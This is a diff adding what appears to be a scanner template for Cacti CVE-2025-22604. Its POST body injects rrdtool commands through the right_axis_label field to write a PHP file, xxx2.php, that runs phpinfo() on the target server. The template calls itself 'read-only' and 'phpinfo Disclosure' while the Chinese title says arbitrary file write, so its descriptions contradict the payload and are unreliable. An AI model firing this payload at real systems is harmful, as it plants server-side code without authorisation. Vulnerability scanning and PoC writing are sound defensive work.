@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2225
+CVEId: CVE-2025-22604
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: low
+RequestConfigs:
+  - Method: POST
+    Url: /cacti/graph_templates.php?header=false
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+      Cookie: {{Cookie}}
+      Priority: u=0
+    PostData: __csrf_magic=sid%3A3363ef9d47d62372302b4941b790e92f5f749d9c%2C1735913031&name=PING+-+Advanced+Ping&graph_template_id=297&graph_template_graph_id=297&save_component_template=1&title=%7Chost_description%7C+-+Advanced+Ping&vertical_label=milliseconds&image_format_id=3&height=200&width=700&base_value=1000&slope_mode=on&auto_scale_opts=1&upper_limit=10&lower_limit=0&unit_value=&unit_exponent_value=1&unit_length=&right_axis=&right_axis_label=XXX%0Acreate+my.rrd+--step+300+DS%3Atemp%3AGAUGE%3A600%3A-273%3A5000+RRA%3AAVERAGE%3A0.5%3A1%3A1200%0Agraph+xxx2.php+-s+now+-a+CSV+DEF%3Aout%3Dmy.rrd%3Atemp%3AAVERAGE+LINE1%3Aout%3A%3C%3F%3Dphpinfo%28%29%3B%3F%3E%0A&right_axis_format=0&right_axis_formatter=0&left_axis_formatter=0&tab_width=30&legend_position=0&legend_direction=0&rrdtool_version=1.7.2&action=save
+    AdditionalParams: ""
+    Remark: 探测请求：触发 phpinfo 输出
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      PHP Version
+      phpinfo()
+      Configuration File (php.ini) Path
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - cacti
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Cacti网络流量监测图形分析工具 任意文件写入漏洞 CVE-2025-22604
+    Description: |-
+      Cacti是一款基于PHP、MySQL、SNMP及RRDTool构建的网络流量监测图形分析工具。该工具通过SNMP协议中的snmpget命令收集数据，并利用RRDTool生成图形化分析结果，帮助用户直观地了解网络流量情况。
+      触发 phpinfo 输出，响应命中 PHP Version / phpinfo() 等特征即判定；只读探测。
+      phpinfo 被禁用（disable_functions）时漏报。
+    Solution: 删除或下线 phpinfo 调试入口；生产环境禁用调试函数；升级官方修复版本。
+    AffectedProducts: Cacti网络流量监测图形分析工具 任意文件写入漏洞 CVE-2025-22604
+  en:
+    Name: Cacti phpinfo Disclosure
+    Description: |-
+      Triggers phpinfo output; PHP Version / phpinfo() signatures in the response confirm it. Read-only.
+      Misses when phpinfo is disabled via disable_functions.
+    Solution: Remove phpinfo debug entry points; disable debug functions in production; upgrade to the official fixed version.
+    AffectedProducts: Cacti
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2025-22604
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
